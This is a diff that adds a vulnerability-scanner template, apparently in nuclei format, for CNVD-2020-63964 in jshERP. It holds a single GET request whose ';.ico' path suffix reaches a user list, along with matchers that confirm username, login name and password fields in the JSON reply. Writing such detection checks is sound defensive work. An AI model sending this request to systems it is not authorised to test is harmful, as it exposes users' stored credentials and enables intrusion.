@@ -1,0 +1,37 @@
+id: CNVD-2020-63964
+name: jshERP - Information Disclosure
+author: brucelsone
+severity: high
+description: jshERP that can reveal sensitive information including system credentials without credentials.
+tags:
+- cnvd
+- cnvd2020
+- jsherp
+- disclosure
+- vuln
+- nuclei
+references:
+- https://cn-sec.com/archives/1798444.html
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /jshERP-boot/user/getAllList;.ico
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"username":'
+    - '"loginName":'
+    - '"password":'
+  - type: word
+    part: header
+    words:
+    - application/json
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
